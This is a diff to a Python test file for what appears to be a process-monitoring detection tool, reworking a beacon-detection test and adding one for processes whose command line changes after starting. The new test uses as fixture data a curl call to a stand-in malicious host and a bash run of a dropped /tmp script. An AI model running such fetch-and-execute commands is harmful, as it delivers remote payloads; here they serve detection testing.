@@ -12,6 +12,7 @@ import subprocess
 import sys
 import threading
 import time
+from dataclasses import replace
 from pathlib import Path
 
 import pytest
@@ -19,7 +20,7 @@ import pytest
 from aegis.models import BehaviorEvent, BehaviorKind, DetectionLayer, Indicator, IndicatorKind
 from aegis.realtime.attribution import describe_process, wall_clock
 from aegis.realtime.behavior import BehaviorEngine
-from aegis.realtime.procmon import HAVE_PSUTIL, ProcessMonitor
+from aegis.realtime.procmon import HAVE_PSUTIL, ProcessMonitor, _ProcInfo
 
 try:  # pragma: no cover - mirrors the module under test
     import psutil
@@ -414,24 +415,57 @@ def test_calling_the_same_server_again_counts_again(config, bus, loopback_server
     assert not connects(monitor.poll_once(), loopback_server), "stare połączenia zgłoszone ponownie"
 
 
-def test_beacon_is_recognised_from_real_connections(config, bus, loopback_server, monkeypatch):
+def test_beacon_is_recognised_from_real_connections(config, bus, monkeypatch):
     """From the socket table to the rule, with only the clock made up."""
     from aegis.realtime import procmon as module
 
+    # Other tests running at the same time would spoil the rhythm: they call 127.0.0.1, too.
+    host = f"127.{os.getpid() % 250 + 1}.7.{os.getpid() // 250 % 250 + 1}"
+    try:
+        server = socket.create_server((host, 0))
+    except OSError:                          # only Linux has more than one such address
+        host, server = "127.0.0.1", socket.create_server(("127.0.0.1", 0))
     engine = BehaviorEngine(config, bus)
     monitor = ProcessMonitor(config, bus, engine)
     clock = [1_000_000.0]
     monkeypatch.setattr(module.time, "time", lambda: clock[0])
     monitor.poll_once()
     fired = set()
-    for _ in range(8):
-        clock[0] += 5.0
-        socket.create_connection(("127.0.0.1", loopback_server), timeout=5).close()
-        monitor.poll_once()
-        for verdict in engine.verdicts():
-            fired |= {d.rule for d in verdict.detections}
+    with server:
+        for _ in range(8):
+            clock[0] += 5.0
+            with socket.create_connection(server.getsockname(), timeout=5):
+                called, _ = server.accept()
+            monitor.poll_once()
+            called.close()
+            for verdict in engine.verdicts():
+                fired |= {d.rule for d in verdict.detections}
     rules = {d.rule for state in engine._actors.values() for d in state.detections}  # noqa: SLF001
     assert "beacon_pattern" in rules | fired
+
+
+def test_a_process_is_looked_at_again_once_it_has_become_what_it_is_there_for(config, bus):
+    """It begins as a copy of whoever starts it.  Seen in that very moment, it used to
+    remain a copy: nobody ever heard of the command it was started for."""
+    monitor = ProcessMonitor(config, bus, RecordingEngine())
+    shell = _ProcInfo(70, "bash", ppid=1, exe="/usr/bin/bash", cmdline="bash kopia.sh", create_time=1.0)
+    begun = _ProcInfo(71, "bash", ppid=70, exe="/usr/bin/bash", cmdline="bash kopia.sh", create_time=5.0)
+    curl = replace(begun, name="curl", exe="/usr/bin/curl", cmdline="curl http://zly.example/a")
+    script = replace(begun, cmdline="bash /tmp/zly.sh")
+    server = _ProcInfo(80, "postgres", ppid=1, exe="/usr/bin/postgres", cmdline="postgres: idle", create_time=2.0)
+
+    def started(known: list[_ProcInfo], now: list[_ProcInfo]) -> list[str]:
+        monitor._known = {info.pid: info for info in known}          # noqa: SLF001
+        events = monitor._process_events({info.pid: info for info in now}, 9.0)      # noqa: SLF001
+        return [event.cmdline for event in events if event.kind is BehaviorKind.PROCESS_START]
+
+    for become in (curl, script):
+        assert started([shell, begun], [shell, become]) == [become.cmdline]
+        assert started([shell, become], [shell, become]) == []
+    # A title that says what somebody is doing, and a program that has been updated.
+    assert started([server], [replace(server, cmdline="postgres: SELECT")]) == []
+    updated = replace(server, exe="/usr/bin/postgres (deleted)")
+    assert started([server], [updated]) == started([updated], [updated]) == []
 
 
 def test_incoming_connections_are_not_reported(config, bus, monitor_backend):
